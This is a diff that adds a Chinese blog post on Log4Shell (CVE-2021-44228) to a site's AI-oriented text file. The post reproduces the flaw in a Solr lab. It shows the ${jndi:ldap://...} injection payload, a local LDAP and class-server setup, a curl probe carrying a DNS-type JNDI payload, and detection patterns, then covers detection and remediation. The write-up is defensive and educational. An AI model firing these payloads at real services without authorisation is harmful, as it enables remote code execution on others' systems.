@@ -2,9 +2,138 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 200 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 201 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
+
+
+---
+## Log4Shell：写进日志就等于执行代码
+
+- URL: https://www.souljian.cn/p/log4shell-cve-2021-44228/
+- 分类: 漏洞
+- 标签: Log4j、Log4Shell、CVE-2021-44228、JNDI、RCE、漏洞应急
+- 发布: 2026-12-04 / 更新: 2026-12-04
+- 摘要: Log4j2 在格式化日志时会求值 ${jndi:...}，于是任何被记进日志的用户输入都是代码入口。本文在 Solr 8.11.0 + log4j 2.14.1 上完整实测，讲清三段链路与 400 状态码的坑。
+
+
+## 一句话结论
+
+Log4j2 在**格式化日志消息**时会求值 `${...}` 里的 Lookup，其中包括 `${jndi:ldap://...}`——所以"这个字符串被写进日志"就等于"这个字符串被执行"。本次实测里，Solr 管理接口把 `action` 参数原样记进日志，一个带 JNDI 的请求就让服务端加载了远程类。**注意：响应是 400，但命令已经执行完毕**，这跟 Spring Data REST 那个洞一样，状态码不是判据。
+
+## 影响面与版本
+
+| 项目 | 内容 |
+|---|---|
+| 受影响 | log4j-core 2.0-beta9 – 2.14.1 |
+| 已修复 | 2.15.0 起逐步收紧（2.16 移除消息 Lookup、2.17 处理更多场景） |
+| 第二条件 | JDK 允许远程 classbase（8u191 之前默认允许） |
+| 实环境 | vulhub `log4j/CVE-2021-44228`，Solr 8.11.0 + `log4j-core-2.14.1.jar`（`/opt/solr/server/lib/ext/`），OpenJDK 1.8.0_102，8983，容器内 root |
+
+两条边界要分清：**log4j 版本决定"有没有 JNDI 求值"**（这是 Source 侧），**JDK 版本决定"JNDI 能不能变成远程类加载"**（这是 Sink 侧）。版本对上了、JDK 是新的，你会看到出网但没有执行——这一点在排查时非常容易误判成"没中"。
+
+## 为什么"写日志"等于"执行代码"
+
+**Lookup 是格式化的一部分。** Log4j2 的日志消息不是纯文本，格式化时会扫描 `${...}`，把它当成 Lookup 去解析：`${env:HOME}` 取环境变量、`${sys:java.version}` 取系统属性、`${java:runtime}` 取运行时信息。这是特性，不是漏洞——问题在于某个 Lookup 的能力太大。
+
+**`${jndi:...}` 就是那个能力过大的 Lookup。** `JndiLookup` 会把冒号后面的地址交给 JNDI 的 `lookup`。JNDI 支持 LDAP/RMI 等协议，而 LDAP 返回的 `Reference` 里可以带 `javaCodeBase`（远程类的下载地址）——**JNDI 会去那个地址把 class 下载下来并实例化**，类的静态初始化块随之执行。三段串起来就是：日志字符串 → JNDI 查询 → 远程类加载 → 代码执行。
+
+**为什么"写日志"这么容易发生。** 因为日志几乎是所有框架的默认动作：请求参数、请求头（`User-Agent`、`X-Forwarded-For`）、异常消息、SQL、错误输入——只要有一处被 `log.info(...)` 之类记下来，入口就成立。本次是 Solr 把 `action` 参数写进日志，**不需要任何特殊接口**。
+
+**为什么这洞当年杀伤力那么大。** 一是 log4j 的装机量（几乎每个 Java 项目都间接依赖），二是入口的普适性（任何日志点都算），三是利用成本极低（一个字符串）。三件事叠在一起，才有了"全互联网同时应急"的场面。
+
+## 实测
+
+环境：vulhub `log4j/CVE-2021-44228`，Solr 8.11.0 + log4j-core 2.14.1，OpenJDK 1.8.0_102，8983，容器内 root。JNDI 服务用 marshalsec `LDAPRefServer` 监听 1389，指向 `http://192.168.31.248:8888/#Exploit`；8888 上 python http.server 提供 `Exploit.class`（版本 52，static 块里执行 `touch /tmp/log4j_proof`）。
+
+**第一段：基线。**
+
+```bash
+curl -sS -o /dev/null -w '%{http_code}\n' 'http://127.0.0.1:8983/solr/admin/cores?action=STATUS'
+```
+
+```text
+200
+```
+
+**第二段：注入。** 把 `action` 参数的值换成 `${jndi:ldap://192.168.31.248:1389/Exploit}` 的 URL 编码形式：
+
+```text
+HTTP 400
+```
+
+**第三段：JNDI 侧日志。**
+
+```text
+Send LDAP reference result for Exploit redirecting to http://192.168.31.248:8888/Exploit.class
+```
+
+这条出现两次，因为我把请求重放过一次。
+
+**第四段：容器内。**
+
+```bash
+docker exec cve-2021-44228-solr-1 ls -l /tmp/log4j_proof
+```
+
+```text
+-rw-r--r-- 1 root root 0 Dec  3 17:34 /tmp/log4j_proof
+```
+
+删除该文件后重放同一请求，文件再次出现——可复现。
+
+**三个必须讲清楚的点：**
+
+1. **payload 一定要 URL 编码，curl 还要加 `-g`。** `${`、`}` 这些字符在 URL 里必须编码成 `%24%7B`、`%7D` 才能原样送达；而 curl 默认会把 `{}`、`[]` 当通配展开，不加 `-g` 时本地就把它改掉了——**这一步错了，你会看到请求根本没带 payload，然后误判"目标不受影响"**。
+2. **400 不是失败。** Solr 拒掉的是"不认识的 action 值"，而**日志在拒绝之前就已经写完了**，Lookup 也已经求值。判断是否打通只能看第三段（JNDI 有没有回连）和第四段（落地物）。这和"看响应码判断有没有打穿"的直觉完全相反。
+3. **JDK 版本决定后半段。** 本次是 8u102，`trustURLCodebase` 默认为 true，远程 classbase 能加载；换成 8u191 之后，你会看到第三段的日志照旧出现（JNDI 求值、LDAP 回连都成功），但第四段不会有文件——**这说明"没有落地物"不等于"没有被触发"**。
+
+## 怎么发现目标受影响
+
+```bash
+# 1) 服务指纹
+curl -sSI --max-time 5 http://<target>:8983/solr/
+
+# 2) 无害探测：DNS 型 payload，只看目标有没有解析请求（不发 LDAP、不加载类）
+curl -sS -o /dev/null -w '%{http_code}\n' -g \
+  'http://<target>:8983/solr/admin/cores?action=%24%7Bjndi:dns://<你的域名>%7D'
+
+# 3) 主机侧：确认 log4j 版本（有权限时）
+find / -name 'log4j-core-*.jar' 2>/dev/null
+```
+
+判断依据：
+
+1. **`X-Powered-By` 与 Solr/Lucene 特征**：本次目标是 Solr，管理接口路径 `/solr/admin/*`、响应里的 `Lucene` 版本串都是指纹。但**这个洞不挑应用**，任何 Java 服务都可能是入口。
+2. **`${jndi:` 探测优先用 DNS 型**：`${jndi:dns://...}` 只让目标发一次 DNS 查询，不涉及类加载，副作用最小。**有 DNS 记录就说明 log4j 求值了**，这是最干净的判定。
+3. **别用 LDAP 型做探测**：会真的触发远程类加载，即使你用的是无害的 static 块，也可能在目标上落下文件、触发告警。**探测和验证要分清**。
+4. **版本判定要靠 jar**：能上主机就 `find` 一下 `log4j-core-*.jar`，看到 2.0-beta9 到 2.14.1 之间即可疑；看不到就退回行为探测。
+5. **JDK 版本**：`java -version` 或镜像基础信息。8u191 之前才有可能远程加载类。
+
+## 检测与日志
+
+- **请求里的编码形态**：access log 里出现 `%24%7Bjndi`、`${jndi:`、`%7B` 与 `jndi:` 的组合，是这条链最强特征。**扫描器常用 `lower:`/`upper:` 混淆（`${${lower:j}ndi:`）**，规则要覆盖这类变形。
+- **出站连接**：目标主动连 1389（LDAP）、1099（RMI）、或连陌生域名的 80/443 下载 `.class`。**出口侧流量是这条链最可靠的证据**，因为它在"求值成功"时必然发生。
+- **DNS 回连**：`${jndi:dns://}` 或者域名形式的 LDAP 地址都会产生解析请求。DNS 日志是零成本的全局探针。
+- **日志里的 payload 本身**：log4j 求值后，日志里通常留下"求值后的结果"而不是原文——**这意味着日志里查 `${jndi:` 可能查不到**，反而是请求侧（access log、WAF）更可靠。
+- **配置开关**：检查是否设置了 `log4j2.formatMsgNoLookups=true` 或 `-Dlog4j2.formatMsgNoLookups=true`（2.10 起有效），以及是否移除了 `JndiLookup` 类。
+- 真实日志行（log4j 在求值失败时记录什么、Solr 日志的字段）需要抄录后再定规则。
+
+## 修复
+
+1. **升级 log4j-core 到 2.17.0 或更高**。别停在 2.15.0——2.15 只处理了部分场景，2.16 才移除消息 Lookup，2.17 修了 DoS。**这是唯一根治手段**。
+2. **过渡期缓解**：设置 `log4j2.formatMsgNoLookups=true`，或从 jar 里删掉 `JndiLookup.class`。**这两条都要按"临时"对待**，因为换条链、换个 Lookup 就可能失效。
+3. **升级 JDK 到 8u191+**：`trustURLCodebase` 默认 false，远程类加载断掉。但这只堵 Sink，**log4j 的求值仍然会发生、JNDI 仍然会出网**，别当成修复。
+4. **出口收口**：应用容器禁止主动外连、DNS 只走受控解析器。**这是这条链最有效的一道闸**——不管 log4j 怎么求值，出不去就没法加载类。
+5. **依赖排查**：log4j 常常是传递依赖，直接依赖里看不到。用 SCA 工具扫全量 jar，别只看 `pom.xml` 第一层。
+6. **按已失陷排查**：查目标侧出网记录（1389/1099/陌生域名）、`/tmp` 与 `/dev/shm` 新增文件、JVM 子进程、Web 目录新增文件。**注意"没落地物"不等于没被触发**——远程类加载失败也会留下 JNDI 出网痕迹。
+
+## 延伸阅读
+
+- [Fastjson 1.2.24 JNDI 注入](https://www.souljian.cn/p/fastjson-1-2-24-jndi-rce/)——同样是 JNDI 入水口，靠反序列化而非日志
+- [Spring4Shell](https://www.souljian.cn/p/spring4shell-cve-2022-22965/)——Java 生态里另一个"默认配置就是洞"的例子
+- [代码执行与命令执行的区别](https://www.souljian.cn/p/rce-code-execution-vs-command-execution/)——Lookup 求值算哪一类
+
 
 
 ---
